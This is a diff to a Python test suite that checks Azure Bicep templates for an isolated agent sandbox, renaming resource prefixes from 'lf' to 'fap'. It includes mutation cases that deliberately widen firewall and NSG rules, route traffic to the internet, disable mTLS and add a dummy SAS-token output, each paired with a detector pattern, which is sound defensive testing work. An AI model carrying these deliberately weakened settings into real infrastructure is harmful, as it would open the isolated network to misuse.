@@ -31,7 +31,7 @@ job (the only job definition, digest-pinned, no identity).
 WI#27 adds the push host and pins it here: a VM in its own subnet (snet-build, its own NSG with
 no inbound rule and its own route table to the firewall), no public IP, no password login,
 Trusted Launch and encryption at host, an OS image pinned by version, and the push identity
-(id-lf-push) attached to it alone; AcrPush on exactly the two registries for that identity
+(id-fap-push) attached to it alone; AcrPush on exactly the two registries for that identity
 alone; the firewall's build-host collection (MCR and the package indexes, from snet-build
 only); the private-endpoint NSG admitting snet-build to both registries' endpoints. And the
 image-allowlist contract (R-IMAGE-ALLOWLIST, #28): every container image reference in the
@@ -100,19 +100,19 @@ MAIN = INFRA / "main.bicep"
 DEPLOY_SH = INFRA / "deploy.sh"
 TEMPLATES = sorted(INFRA.rglob("*.bicep"))
 
-SUBSCRIPTION = os.environ.get("LF_POC_SUBSCRIPTION", "development-platfrom-st")
+SUBSCRIPTION = os.environ.get("FAP_POC_SUBSCRIPTION", "development-platfrom-st")
 # The operator's second deployment pass (WI#24): the gateway environment's static IP. When
 # set, the azure-marked what-if passes it like infra/deploy.sh does.
-GATEWAY_STATIC_IP = os.environ.get("LF_POC_GATEWAY_STATIC_IP", "")
+GATEWAY_STATIC_IP = os.environ.get("FAP_POC_GATEWAY_STATIC_IP", "")
 
 # Built-in roles: AcrPull for the two pull identities on the gateway registry, and (WI#27)
 # AcrPush for the push identity on each of the two registries. The only roles the templates
 # may assign.
 ACR_PULL_ROLE_ID = "7f951dda-4ed3-4680-a7ca-43fe172d538d"
 ACR_PUSH_ROLE_ID = "8311e382-0749-4cb8-b61a-304f252e45ec"
-PULL_IDENTITY_NAMES = {"id-lf-sandbox-pull", "id-lf-gateway"}
+PULL_IDENTITY_NAMES = {"id-fap-sandbox-pull", "id-fap-gateway"}
 # The push host's identity (WI#27): AcrPush on both registries, attached to the push host VM only.
-PUSH_IDENTITY_NAME = "id-lf-push"
+PUSH_IDENTITY_NAME = "id-fap-push"
 IDENTITY_NAMES = PULL_IDENTITY_NAMES | {PUSH_IDENTITY_NAME}
 
 # Every resource declaration in the compiled tree (main + nested modules), by type:
@@ -319,10 +319,10 @@ GATEWAY_DNS_MODULE_TYPES = sorted([*GATEWAY_DNS_TYPES.values(), "Microsoft.Netwo
                                    "Microsoft.Network/dnsResolverPolicies/dnsSecurityRules"])
 
 # The NSGs, one per subnet, by the names main passes.
-GATEWAY_NSG = "nsg-lf-aca-infra"
-SANDBOX_NSG = "nsg-lf-aca-sandbox"
-PE_NSG = "nsg-lf-private-endpoints"
-BUILD_NSG = "nsg-lf-build"
+GATEWAY_NSG = "nsg-fap-aca-infra"
+SANDBOX_NSG = "nsg-fap-aca-sandbox"
+PE_NSG = "nsg-fap-private-endpoints"
+BUILD_NSG = "nsg-fap-build"
 # The complete rule set of each NSG, per direction:
 #   name -> (access, priority, protocol, source, source port, destination, destination port).
 # Placeholders: "<infra>" the gateway subnet prefix, "<sandbox>" the sandbox subnet prefix,
@@ -484,9 +484,9 @@ VNET_KEYS = {"addressSpace", "subnets"}
 # endpoint direct (with private-endpoint network policies Enabled, a wider route covering an
 # endpoint could otherwise hairpin pulls through the firewall). No other route may cover an
 # endpoint. Placeholders as in EXPECTED_NSG_RULES, plus "<firewall-ip>" (main's firewallPrivateIp).
-GATEWAY_RT = "rt-lf-aca-infra"
-SANDBOX_RT = "rt-lf-aca-sandbox"
-BUILD_RT = "rt-lf-build"
+GATEWAY_RT = "rt-fap-aca-infra"
+SANDBOX_RT = "rt-fap-aca-sandbox"
+BUILD_RT = "rt-fap-build"
 SUBNET_ROUTE_TABLES = {ACA_SUBNET_NAME: GATEWAY_RT, SANDBOX_SUBNET_NAME: SANDBOX_RT, BUILD_SUBNET_NAME: BUILD_RT}
 EXPECTED_ROUTES = {
     GATEWAY_RT: {"default-to-firewall": ("0.0.0.0/0", "VirtualAppliance", "<firewall-ip>"),
@@ -517,8 +517,8 @@ EXPECTED_FIREWALL_IP_GUARD = (
 #   group -> (priority, {collection -> (priority, action, {rule -> (sources, protocols, target FQDNs)})}).
 # "<infra>"/"<sandbox>" are the ACA subnet prefixes, "<build>" snet-build's (WI#27). The deny-all
 # group is the lowest priority.
-FIREWALL_NAME = "afw-lf-agent-poc"
-FIREWALL_POLICY = "afwp-lf-agent-poc"
+FIREWALL_NAME = "afw-fap-agent-poc"
+FIREWALL_POLICY = "afwp-fap-agent-poc"
 FIREWALL_MODULE_TYPES = sorted(["Microsoft.Network/azureFirewalls", "Microsoft.Network/firewallPolicies",
                                 "Microsoft.Network/firewallPolicies/ruleCollectionGroups",
                                 "Microsoft.Network/firewallPolicies/ruleCollectionGroups",
@@ -567,16 +567,16 @@ DNS_STATED_EXCEPTIONS = frozenset({"privatelink.azurecr.io"})
 
 # WI#16 DNS resolver policy. Rules: name -> (priority, action, domain list). `.` is Block at the
 # lowest priority from the first deploy and never Alert; no rule may be Alert or disabled.
-DNS_POLICY = "dnspol-lf-agent-poc"
+DNS_POLICY = "dnspol-fap-agent-poc"
 DNS_POLICY_MODULE_TYPES = sorted(["Microsoft.Network/dnsResolverPolicies", "Microsoft.Network/dnsResolverDomainLists",
                                   "Microsoft.Network/dnsResolverDomainLists",
                                   "Microsoft.Network/dnsResolverPolicies/dnsSecurityRules",
                                   "Microsoft.Network/dnsResolverPolicies/dnsSecurityRules",
                                   "Microsoft.Network/dnsResolverPolicies/virtualNetworkLinks",
                                   "Microsoft.Insights/diagnosticSettings"])
-EXPECTED_DNS_RULES = {"allow-platform": (100, "Allow", "dnsdl-lf-allow"),
-                      "allow-gateway": (110, "Allow", "dnsdl-lf-gateway"),
-                      "block-all": (65000, "Block", "dnsdl-lf-block-all")}
+EXPECTED_DNS_RULES = {"allow-platform": (100, "Allow", "dnsdl-fap-allow"),
+                      "allow-gateway": (110, "Allow", "dnsdl-fap-gateway"),
+                      "block-all": (65000, "Block", "dnsdl-fap-block-all")}
 # The allowlist, exactly ("<gateway-registry>"/"<sandbox-registry>": the registries' names main
 # passes, "<location>": the PoC region). Not in it yet, by design: the exact hcp and CNAME-target
 # names the probe job's observation shows, each reviewed before it is added.
@@ -592,7 +592,7 @@ DNS_BLOCK_ALL = (".",)
 
 # WI#16 flow log: on the sandbox subnet, in the subscription's existing Network Watcher (the one
 # deployment outside the PoC resource group), writing to the PoC's own storage account.
-FLOW_LOG_NAME = "fl-lf-aca-sandbox"
+FLOW_LOG_NAME = "fl-fap-aca-sandbox"
 FLOW_LOG_RETENTION_DAYS = 30
 EXPECTED_FLOW_LOG_PROPERTIES = {"targetResourceId": "[parameters('targetSubnetId')]",
                                 "storageId": "[parameters('storageAccountId')]", "enabled": True,
@@ -613,7 +613,7 @@ EXPECTED_STORAGE = ("StorageV2", {"name": "Standard_LRS"}, {
 # pinned by digest (the linux/amd64 manifest of mcr.microsoft.com/azurelinux/base/core:3.0, read
 # from MCR on 2026-10-15 with `docker buildx imagetools inspect` and checked against the registry
 # API's Docker-Content-Digest and the manifest body's sha256).
-PROBE_JOB = "job-lf-egress-probe"
+PROBE_JOB = "job-fap-egress-probe"
 PROBE_IMAGE = ("mcr.microsoft.com/azurelinux/base/core@"
                "sha256:d739e9f630a2e7d5ec02f88b8c5e567b8f44282a98dcb28072be33d859dbaa31")
 EXPECTED_PROBE_JOB_PROPERTIES = {
@@ -632,8 +632,8 @@ EXPECTED_PROBE_JOB_PROPERTIES = {
 # for this subscription in the region (`az vm list-skus`: NotAvailableForSubscription, read
 # 2026-10-18), and the newer B-series families (Basv2, Bsv2) have a zero core quota on it (what-if
 # preflight QuotaExceeded, 2026-10-17).
-PUSH_HOST_VM = "vm-lf-push"
-PUSH_HOST_ADMIN = "lfpush"
+PUSH_HOST_VM = "vm-fap-push"
+PUSH_HOST_ADMIN = "fappush"
 PUSH_HOST_SIZE = "Standard_D2als_v6"
 PUSH_HOST_IMAGE = {"publisher": "MicrosoftCBLMariner", "offer": "azure-linux-3", "sku": "azure-linux-3-gen2",
                    "version": "3.20260923.01"}
@@ -659,13 +659,13 @@ PUSH_HOST_SSH_KEYS = [{"path": "[format('/home/{0}/.ssh/authorized_keys', parame
 # in this order (PUSH_HOST_CLOUD_INIT_RUNCMD_ORDER); the package update runs before Docker starts
 # and so before the runbook's gate (security N4); the rules script refuses a missing DOCKER-USER
 # chain instead of creating one nothing jumps to (reviewer N4).
-PUSH_HOST_CLOUD_INIT_SHA256 = "ed9ed9fad85c67aee8d6c6777752d027b00c269ee091d4306c16c8a3c1f60a04"
+PUSH_HOST_CLOUD_INIT_SHA256 = "e600e88142b41a19caa8c7db9ea9864e3660979d05fe29525629307add924133"
 PUSH_HOST_CLOUD_INIT_HEADER = "#cloud-config\n"
 PUSH_HOST_CLOUD_INIT_REQUIRED = (
     "add -d 169.254.169.254/32 -j DROP",
     "add -d 168.63.129.16/32 -p tcp --dport 80 -j DROP",
     "add -d 168.63.129.16/32 -p tcp --dport 32526 -j DROP",
-    "ExecStartPost=/usr/local/sbin/lf-docker-user-rules",
+    "ExecStartPost=/usr/local/sbin/fap-docker-user-rules",
     '"iptables": true',
     '"network-host": false',
     '"security-insecure": false',
@@ -679,7 +679,7 @@ PUSH_HOST_CLOUD_INIT_RUNCMD_ORDER = (
     "  - set -eu\n",
     "  - [tdnf, -y, update]\n",
     "  - [tdnf, -y, install, moby-engine, moby-cli, moby-buildx, jq]\n",
-    '  - [install, -D, -m, "0644", /usr/local/share/lf-push/daemon.json, /etc/docker/daemon.json]\n',
+    '  - [install, -D, -m, "0644", /usr/local/share/fap-push/daemon.json, /etc/docker/daemon.json]\n',
     "  - [systemctl, daemon-reload]\n",
     "  - [systemctl, enable, docker.service]\n",
     "  - [systemctl, restart, docker.service]\n",
@@ -827,9 +827,9 @@ def _aca_expression_path_prefix_match(rtype: str, path: tuple) -> bool:
 # ones task code can reach: the bypass evidence (firewall and DNS logs) and the sandbox
 # environment's console/system logs, kept apart so stdout cannot exhaust the evidence's cap.
 # Each carries the documented daily-cap alert.
-GATEWAY_WORKSPACE = "log-lf-agent-poc"
-EGRESS_WORKSPACE = "log-lf-sandbox-egress"
-SANDBOX_WORKSPACE = "log-lf-sandbox-console"
+GATEWAY_WORKSPACE = "log-fap-agent-poc"
+EGRESS_WORKSPACE = "log-fap-sandbox-egress"
+SANDBOX_WORKSPACE = "log-fap-sandbox-console"
 WORKSPACES = (GATEWAY_WORKSPACE, EGRESS_WORKSPACE, SANDBOX_WORKSPACE)
 CAP_ALERT_QUERY = '_LogOperation | where Category =~ "Ingestion" | where Detail contains "OverQuota"'
 EXPECTED_CAP_ALERT_PROPERTIES = {
@@ -848,8 +848,8 @@ EXPECTED_CAP_ALERT_PROPERTIES = {
 # environment will host the gateway app (WI#13); at most one app with ingress may exist, and
 # only there (MAX_GATEWAY_INGRESS_APPS; WI#13 tightens it to exactly one). The sandbox
 # environment hosts only the sandbox jobs (WI#13) and no app with ingress.
-GATEWAY_ENV = "cae-lf-agent-poc"
-SANDBOX_ENV = "cae-lf-sandbox"
+GATEWAY_ENV = "cae-fap-agent-poc"
+SANDBOX_ENV = "cae-fap-sandbox"
 ENVIRONMENTS = {
     GATEWAY_ENV: (ACA_SUBNET_NAME, "[format('{0}-aca-infra', variables('resourceGroupName'))]", "-aca-infra"),
     SANDBOX_ENV: (SANDBOX_SUBNET_NAME, "[format('{0}-aca-sandbox-infra', variables('resourceGroupName'))]",
@@ -887,13 +887,13 @@ EXPECTED_ENDPOINT_IPS = {"registryEndpointIp": "10.40.1.4", "registryDataEndpoin
 # main passes for it, its pinned properties, and its endpoint's two IP variables (login server,
 # data endpoint). The gateway registry alone carries AcrPull.
 REGISTRIES = {
-    "gateway": ("name", "[format('acrlfagentpoc{0}', variables('suffix'))]", EXPECTED_REGISTRY_PROPERTIES,
+    "gateway": ("name", "[format('acrfapagentpoc{0}', variables('suffix'))]", EXPECTED_REGISTRY_PROPERTIES,
                 ("registryEndpointIp", "registryDataEndpointIp")),
-    "sandbox": ("sandboxName", "[format('acrlfsandbox{0}', variables('suffix'))]", EXPECTED_SANDBOX_REGISTRY_PROPERTIES,
+    "sandbox": ("sandboxName", "[format('acrfapsandbox{0}', variables('suffix'))]", EXPECTED_SANDBOX_REGISTRY_PROPERTIES,
                 ("sandboxRegistryEndpointIp", "sandboxRegistryDataEndpointIp")),
 }
 # The registries' names at deploy time start with these (the what-if tells them apart by name).
-REGISTRY_NAME_PREFIXES = {"gateway": "acrlfagentpoc", "sandbox": "acrlfsandbox"}
+REGISTRY_NAME_PREFIXES = {"gateway": "acrfapagentpoc", "sandbox": "acrfapsandbox"}
 
 
 def _pe_ip_configs(ip_var: str, data_ip_var: str) -> list[dict]:
@@ -967,7 +967,7 @@ def _bicep_cmd() -> list[str]:
 
 # Only the .NET extraction dir of the standalone bicep binary lives here; compiled templates
 # are never written to disk (`--stdout`), so there is nothing to read back.
-_BUILD_DIR = Path(tempfile.mkdtemp(prefix="lf-bicep-"))
+_BUILD_DIR = Path(tempfile.mkdtemp(prefix="fap-bicep-"))
 
 
 def _bicep_env() -> dict[str, str]:
@@ -2355,12 +2355,12 @@ def _check_dns_policy(main: dict) -> None:
 
     # The lists' contents.
     allow = [d.replace(_const("location"), "<location>") for d in
-             _arm_eval(lists["dnsdl-lf-allow"][0]["properties"]["domains"], variables, params)]
+             _arm_eval(lists["dnsdl-fap-allow"][0]["properties"]["domains"], variables, params)]
     _check_dns_parent_rule(allow)
     assert tuple(allow) == EXPECTED_DNS_ALLOWLIST, f"DNS allowlist drifted: {allow}"
-    assert tuple(lists["dnsdl-lf-block-all"][0]["properties"]["domains"]) == DNS_BLOCK_ALL, (
-        f"DNS block-all list drifted: {lists['dnsdl-lf-block-all'][0]['properties']['domains']}")
-    gw_list, gw_tpl = lists["dnsdl-lf-gateway"]
+    assert tuple(lists["dnsdl-fap-block-all"][0]["properties"]["domains"]) == DNS_BLOCK_ALL, (
+        f"DNS block-all list drifted: {lists['dnsdl-fap-block-all'][0]['properties']['domains']}")
+    gw_list, gw_tpl = lists["dnsdl-fap-gateway"]
     assert gw_list["properties"]["domains"] == ["[format('{0}.', parameters('zoneName'))]"], (
         f"DNS gateway list drifted: {gw_list['properties']['domains']}")
     (zone,) = [r for r in _resources(gw_tpl) if r["type"] == GATEWAY_DNS_TYPES["zone"]]
@@ -3046,7 +3046,7 @@ def test_build_refuses_a_module_file(tmp_path):
 def test_main_is_subscription_scope_and_creates_the_one_rg():
     tpl, _ = _build(MAIN)
     assert "subscriptionDeploymentTemplate" in tpl["$schema"]
-    assert tpl["variables"]["resourceGroupName"] == "rg-lf-agent-poc"
+    assert tpl["variables"]["resourceGroupName"] == "rg-fap-agent-poc"
     assert tpl["variables"]["location"] == "swedencentral"
     _check_placement(tpl)
 
@@ -3435,8 +3435,8 @@ MUTATIONS = {
     # (b) AcrPull for a third identity (count pinned).
     "b-acrpull-third-identity": (
         "main.bicep", "      gatewayIdentityName\n    ]",
-        "      gatewayIdentityName\n      'id-lf-extra'\n    ]",
-        "role_assignments", r"AcrPull granted to .*'id-lf-extra'"),
+        "      gatewayIdentityName\n      'id-fap-extra'\n    ]",
+        "role_assignments", r"AcrPull granted to .*'id-fap-extra'"),
     # (b) AcrPull at resource-group scope instead of the registry.
     "b-acrpull-not-scoped-to-registry": (
         "modules/acr.bicep", "    scope: registry\n", "",
@@ -3742,7 +3742,7 @@ MUTATIONS = {
         "          protocol: 'Tcp'\n          sourceAddressPrefix: infraSubnetPrefix\n          sourcePortRange: '*'\n"
         "          destinationAddressPrefix: 'AzureContainerRegistry.SwedenCentral'\n"
         "          destinationPortRange: '443'\n        }\n      }\n      // ---- Gateway outbound: default deny",
-        "network", r"nsg-lf-aca-infra Outbound rules drifted: .*'AllowPlatformAcrPullOutbound'"),
+        "network", r"nsg-fap-aca-infra Outbound rules drifted: .*'AllowPlatformAcrPullOutbound'"),
     "decoy-network-storage-service-tag-added": (
         _Decoy("modules/network.bicep"), "      // ---- Gateway outbound: default deny",
         "      {\n        name: 'AllowStorageOutbound'\n        properties: {\n"
@@ -3750,7 +3750,7 @@ MUTATIONS = {
         "          protocol: 'Tcp'\n          sourceAddressPrefix: infraSubnetPrefix\n          sourcePortRange: '*'\n"
         "          destinationAddressPrefix: 'Storage.SwedenCentral'\n"
         "          destinationPortRange: '443'\n        }\n      }\n      // ---- Gateway outbound: default deny",
-        "network", r"nsg-lf-aca-infra Outbound rules drifted: .*'AllowStorageOutbound'"),
+        "network", r"nsg-fap-aca-infra Outbound rules drifted: .*'AllowStorageOutbound'"),
     "decoy-network-pe-rule-any-port": (
         _Decoy("modules/network.bicep"),
         "          priority: 150\n          protocol: 'Tcp'\n          sourceAddressPrefix: infraSubnetPrefix\n"
@@ -3810,7 +3810,7 @@ MUTATIONS = {
         _Decoy("modules/network.bicep"), "      // ---- Gateway outbound: ACA platform dependencies",
         (_NSG_OUTBOUND_RULE % ("AllowAcrExtraEndpointOutbound", 152, "infraSubnetPrefix", "'10.40.1.8'"))
         + "      // ---- Gateway outbound: ACA platform dependencies",
-        "network", r"nsg-lf-aca-infra Outbound rules drifted: .*'AllowAcrExtraEndpointOutbound'"),
+        "network", r"nsg-fap-aca-infra Outbound rules drifted: .*'AllowAcrExtraEndpointOutbound'"),
     "decoy-network-extra-subnet": (
         _Decoy("modules/network.bicep"), "          privateEndpointNetworkPolicies: 'Enabled'\n        }\n      }\n",
         "          privateEndpointNetworkPolicies: 'Enabled'\n        }\n      }\n      {\n        name: 'snet-other'\n"
@@ -3843,43 +3843,43 @@ MUTATIONS = {
         _Decoy("modules/network.bicep"), "      // ---- Sandbox outbound: default deny",
         (_NSG_OUTBOUND_RULE % ("AllowSandboxGatewayAcrOutbound", 152, "sandboxSubnetPrefix", "registryEndpointIp"))
         + "      // ---- Sandbox outbound: default deny",
-        "network", r"nsg-lf-aca-sandbox Outbound rules drifted: .*'AllowSandboxGatewayAcrOutbound'"),
+        "network", r"nsg-fap-aca-sandbox Outbound rules drifted: .*'AllowSandboxGatewayAcrOutbound'"),
     "decoy-network-gateway-reaches-sandbox-registry": (
         _Decoy("modules/network.bicep"), "      // ---- Gateway outbound: ACA platform dependencies",
         (_NSG_OUTBOUND_RULE % ("AllowGatewaySandboxAcrOutbound", 152, "infraSubnetPrefix", "sandboxRegistryEndpointIp"))
         + "      // ---- Gateway outbound: ACA platform dependencies",
-        "network", r"nsg-lf-aca-infra Outbound rules drifted: .*'AllowGatewaySandboxAcrOutbound'"),
+        "network", r"nsg-fap-aca-infra Outbound rules drifted: .*'AllowGatewaySandboxAcrOutbound'"),
     "decoy-network-sandbox-gateway-rule-whole-vnet": (
         _Decoy("modules/network.bicep"),
         "          priority: 110\n          protocol: 'Tcp'\n          sourceAddressPrefix: sandboxSubnetPrefix\n"
         "          sourcePortRange: '*'\n          destinationAddressPrefix: gatewayDestinationPrefix\n",
         "          priority: 110\n          protocol: 'Tcp'\n          sourceAddressPrefix: sandboxSubnetPrefix\n"
         "          sourcePortRange: '*'\n          destinationAddressPrefix: vnetAddressPrefix\n",
-        "network", r"nsg-lf-aca-sandbox Outbound AllowGatewayOutbound: .*vnetAddressPrefix.* != "),
+        "network", r"nsg-fap-aca-sandbox Outbound AllowGatewayOutbound: .*vnetAddressPrefix.* != "),
     "decoy-network-sandbox-gateway-rule-any-port": (
         _Decoy("modules/network.bicep"),
         "          destinationAddressPrefix: gatewayDestinationPrefix\n          destinationPortRange: '443'\n"
         "        }\n      }\n      // ---- Sandbox outbound: anonymous pulls",
         "          destinationAddressPrefix: gatewayDestinationPrefix\n          destinationPortRange: '*'\n"
         "        }\n      }\n      // ---- Sandbox outbound: anonymous pulls",
-        "network", r"nsg-lf-aca-sandbox Outbound AllowGatewayOutbound: .*'\*'\) != "),
+        "network", r"nsg-fap-aca-sandbox Outbound AllowGatewayOutbound: .*'\*'\) != "),
     "decoy-network-sandbox-dns-any-port": (
         _Decoy("modules/network.bicep"),
         "          sourceAddressPrefix: sandboxSubnetPrefix\n          sourcePortRange: '*'\n"
         "          destinationAddressPrefix: '168.63.129.16'\n          destinationPortRange: '53'",
         "          sourceAddressPrefix: sandboxSubnetPrefix\n          sourcePortRange: '*'\n"
         "          destinationAddressPrefix: '168.63.129.16'\n          destinationPortRange: '*'",
-        "network", r"nsg-lf-aca-sandbox Outbound AllowSandboxAzureDnsOutbound: .*'168\.63\.129\.16', '\*'\) != "),
+        "network", r"nsg-fap-aca-sandbox Outbound AllowSandboxAzureDnsOutbound: .*'168\.63\.129\.16', '\*'\) != "),
     "decoy-network-gateway-inbound-from-whole-vnet": (
         _Decoy("modules/network.bicep"),
         "          priority: 140\n          protocol: 'Tcp'\n          sourceAddressPrefix: sandboxSubnetPrefix\n",
         "          priority: 140\n          protocol: 'Tcp'\n          sourceAddressPrefix: vnetAddressPrefix\n",
-        "network", r"nsg-lf-aca-infra Inbound AllowSandboxToGatewayInbound: .*vnetAddressPrefix.* != "),
+        "network", r"nsg-fap-aca-infra Inbound AllowSandboxToGatewayInbound: .*vnetAddressPrefix.* != "),
     "decoy-network-pe-nsg-outbound-allowed": (
         _Decoy("modules/network.bicep"), "      // ---- Private-endpoint: default deny, both directions",
         (_NSG_OUTBOUND_RULE % ("AllowEndpointOutbound", 100, "privateEndpointSubnetPrefix", "'Internet'"))
         + "      // ---- Private-endpoint: default deny, both directions",
-        "network", r"nsg-lf-private-endpoints Outbound rules drifted: .*'AllowEndpointOutbound'"),
+        "network", r"nsg-fap-private-endpoints Outbound rules drifted: .*'AllowEndpointOutbound'"),
     "decoy-network-pe-nsg-on-sandbox-subnet": (
         _Decoy("modules/network.bicep"),
         "          addressPrefix: sandboxSubnetPrefix\n          networkSecurityGroup: {\n            id: sandboxNsg.id\n",
@@ -3961,18 +3961,18 @@ MUTATIONS = {
     "wiring-env-shared-infrastructure-rg": (
         "main.bicep", "    infrastructureResourceGroupName: '${resourceGroupName}-aca-infra'\n",
         "    infrastructureResourceGroupName: 'rg-shared-platform'\n",
-        "environment", r"environment infrastructure resource group drifted: cae-lf-agent-poc: rg-shared-platform"),
+        "environment", r"environment infrastructure resource group drifted: cae-fap-agent-poc: rg-shared-platform"),
     # WI#24: the sandbox environment is wired like the gateway's, to its own subnet.
     "wiring-sandbox-env-on-gateway-subnet": (
         "main.bicep", "    infraSubnetId: network.outputs.sandboxSubnetId\n", "    infraSubnetId: network.outputs.infraSubnetId\n",
-        "environment", r"cae-lf-sandbox environment subnet output is not the pinned subnet: infraSubnetId"),
+        "environment", r"cae-fap-sandbox environment subnet output is not the pinned subnet: infraSubnetId"),
     "wiring-gateway-env-on-sandbox-subnet": (
         "main.bicep", "    infraSubnetId: network.outputs.infraSubnetId\n", "    infraSubnetId: network.outputs.sandboxSubnetId\n",
-        "environment", r"cae-lf-agent-poc environment subnet output is not the pinned subnet: sandboxSubnetId"),
+        "environment", r"cae-fap-agent-poc environment subnet output is not the pinned subnet: sandboxSubnetId"),
     "wiring-sandbox-env-shares-gateway-infrastructure-rg": (
         "main.bicep", "    infrastructureResourceGroupName: '${resourceGroupName}-aca-sandbox-infra'\n",
         "    infrastructureResourceGroupName: '${resourceGroupName}-aca-infra'\n",
-        "environment", r"environment infrastructure resource group drifted: cae-lf-sandbox: "),
+        "environment", r"environment infrastructure resource group drifted: cae-fap-sandbox: "),
     "wiring-gateway-destination-wider-than-static-ip": (
         "main.bicep", "? '${gatewayStaticIp}/32'", "? '${gatewayStaticIp}/24'",
         "network", r"gateway destination drifted: .*/24"),
@@ -4026,10 +4026,10 @@ MUTATIONS = {
     # The gateway environment's private DNS: its own domain and static IP, the PoC VNet, nothing else.
     "wiring-gateway-dns-zone-from-sandbox-env": (
         "main.bicep", "    zoneName: environment.outputs.defaultDomain\n", "    zoneName: sandboxEnvironment.outputs.defaultDomain\n",
-        "gateway_dns", r"gateway DNS zone name is not the gateway environment's: lf-poc-aca-sandbox-env"),
+        "gateway_dns", r"gateway DNS zone name is not the gateway environment's: fap-poc-aca-sandbox-env"),
     "wiring-gateway-dns-record-to-sandbox-env": (
         "main.bicep", "    staticIp: environment.outputs.staticIp\n", "    staticIp: sandboxEnvironment.outputs.staticIp\n",
-        "gateway_dns", r"gateway DNS record target is not the gateway environment's: lf-poc-aca-sandbox-env"),
+        "gateway_dns", r"gateway DNS record target is not the gateway environment's: fap-poc-aca-sandbox-env"),
     "wiring-gateway-dns-record-to-env-id": (
         "main.bicep", "    staticIp: environment.outputs.staticIp\n", "    staticIp: environment.outputs.id\n",
         "gateway_dns", r"gateway DNS record target is not the environment's staticIp: id = "),
@@ -4057,15 +4057,15 @@ MUTATIONS = {
         "gateway_ingress", r"gateway environment hosts 2 apps with ingress \(at most 1\)"),
     "decoy-sandbox-env-ingress-app": (
         _Decoy("modules/containerAppsEnv.bicep", symbol="sandboxEnvironment"), _APPEND, _INGRESS_APP % ("1", "1"),
-        "gateway_ingress", r"app with ingress outside the gateway environment: \{'cae-lf-sandbox'"),
+        "gateway_ingress", r"app with ingress outside the gateway environment: \{'cae-fap-sandbox'"),
     # The sandbox environment is checked like the gateway's (only its module is repointed here).
     "decoy-sandbox-env-external": (
         _Decoy("modules/containerAppsEnv.bicep", symbol="sandboxEnvironment"), "      internal: true", "      internal: false",
-        "environment", r"environment is not internal: cae-lf-sandbox"),
+        "environment", r"environment is not internal: cae-fap-sandbox"),
     "decoy-sandbox-env-mtls-disabled": (
         _Decoy("modules/containerAppsEnv.bicep", symbol="sandboxEnvironment"), "      mtls: {\n        enabled: true",
         "      mtls: {\n        enabled: false",
-        "environment", r"mTLS between apps is off: cae-lf-sandbox"),
+        "environment", r"mTLS between apps is off: cae-fap-sandbox"),
     "decoy-sandbox-env-diag-console-logs-disabled": (
         _Decoy("modules/containerAppsEnv.bicep", symbol="sandboxEnvironment"),
         "        category: 'ContainerAppConsoleLogs'\n        enabled: true",
@@ -4079,11 +4079,11 @@ MUTATIONS = {
         "main.bicep", "param infraSubnetPrefix string = '10.40.0.0/24'", "param infraSubnetPrefix string = '10.40.0.0/16'",
         "network", r"main parameters drifted: .*'infraSubnetPrefix': '10\.40\.0\.0/16'"),
     "wiring-module-in-other-rg": (
-        "main.bicep", "  name: 'lf-poc-logs'\n  scope: rg\n", "  name: 'lf-poc-logs'\n  scope: resourceGroup('rg-other')\n",
-        "placement", r"module deployed outside the PoC resource group: lf-poc-logs"),
+        "main.bicep", "  name: 'fap-poc-logs'\n  scope: rg\n", "  name: 'fap-poc-logs'\n  scope: resourceGroup('rg-other')\n",
+        "placement", r"module deployed outside the PoC resource group: fap-poc-logs"),
     "main-output-sas-url": (
         "main.bicep", _APPEND,
-        "\noutput storageEndpoint string = 'https://lfstore.blob.${az.environment().suffixes.storage}/c?"
+        "\noutput storageEndpoint string = 'https://fapstore.blob.${az.environment().suffixes.storage}/c?"
         "sv=2022-11-02&ss=b&srt=co&sp=rl&sig=bm90LWEtcmVhbC1zaWduYXR1cmU%3D'\n",
         "credentials", r"credential-shaped value: &sig="),
     "main-output-added": (
@@ -4176,14 +4176,14 @@ MUTATIONS = {
         _Decoy("modules/network.bicep"),
         "      {\n        name: 'registry-endpoint-direct'\n        properties: {\n"
         "          addressPrefix: '${sandboxRegistryEndpointIp}/32'\n          nextHopType: 'VnetLocal'\n        }\n      }\n", "",
-        "routes", r"route table rt-lf-aca-sandbox routes drifted"),
+        "routes", r"route table rt-fap-aca-sandbox routes drifted"),
     "decoy-network-route-widened-over-registry-endpoints": (
         _Decoy("modules/network.bicep"), "        name: 'registry-endpoint-direct'\n        properties: {\n"
         "          addressPrefix: '${sandboxRegistryEndpointIp}/32'\n          nextHopType: 'VnetLocal'\n",
         "        name: 'registry-endpoint-direct'\n        properties: {\n"
         "          addressPrefix: privateEndpointSubnetPrefix\n          nextHopType: 'VirtualAppliance'\n"
         "          nextHopIpAddress: firewallPrivateIp\n",
-        "routes", r"route table rt-lf-aca-sandbox routes drifted: .*privateEndpointSubnetPrefix"),
+        "routes", r"route table rt-fap-aca-sandbox routes drifted: .*privateEndpointSubnetPrefix"),
     "decoy-network-default-route-removed": (
         _Decoy("modules/network.bicep"),
         "  name: routeTableName\n  location: location\n  tags: tags\n  properties: {\n    disableBgpRoutePropagation: true\n"
@@ -4191,7 +4191,7 @@ MUTATIONS = {
         "          nextHopType: 'VirtualAppliance'\n          nextHopIpAddress: firewallPrivateIp\n        }\n      }\n",
         "  name: routeTableName\n  location: location\n  tags: tags\n  properties: {\n    disableBgpRoutePropagation: true\n"
         "    routes: [\n",
-        "routes", r"route table rt-lf-aca-infra routes drifted"),
+        "routes", r"route table rt-fap-aca-infra routes drifted"),
     "decoy-network-default-route-to-internet": (
         _Decoy("modules/network.bicep"),
         "  name: sandboxRouteTableName\n  location: location\n  tags: tags\n  properties: {\n    disableBgpRoutePropagation: true\n"
@@ -4200,12 +4200,12 @@ MUTATIONS = {
         "  name: sandboxRouteTableName\n  location: location\n  tags: tags\n  properties: {\n    disableBgpRoutePropagation: true\n"
         "    routes: [\n      {\n        name: 'default-to-firewall'\n        properties: {\n          addressPrefix: '0.0.0.0/0'\n"
         "          nextHopType: 'Internet'\n",
-        "routes", r"route table rt-lf-aca-sandbox routes drifted: .*'Internet'"),
+        "routes", r"route table rt-fap-aca-sandbox routes drifted: .*'Internet'"),
     "decoy-network-route-propagation-on": (
         _Decoy("modules/network.bicep"),
         "  name: sandboxRouteTableName\n  location: location\n  tags: tags\n  properties: {\n    disableBgpRoutePropagation: true",
         "  name: sandboxRouteTableName\n  location: location\n  tags: tags\n  properties: {\n    disableBgpRoutePropagation: false",
-        "routes", r"route table rt-lf-aca-sandbox propagates gateway routes"),
+        "routes", r"route table rt-fap-aca-sandbox propagates gateway routes"),
     "wiring-firewall-private-ip-index": (
